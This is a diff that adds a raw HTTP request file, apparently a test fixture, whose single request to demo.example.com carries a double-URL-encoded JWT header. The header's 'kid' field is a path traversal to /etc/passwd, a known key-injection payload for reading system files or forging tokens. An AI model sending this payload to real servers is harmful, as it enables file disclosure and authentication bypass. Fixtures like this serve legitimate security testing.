@@ -1,0 +1,4 @@
+GET /a?id=%257B%2522kid%2522%253A%2522..%252F..%252F..%252F..%252Fetc%252Fpasswd%2522%252C%2522alg%2522%253A%2522RS256%2522%257D HTTP/1.1
+Host: demo.example.com
+Connection: close
+
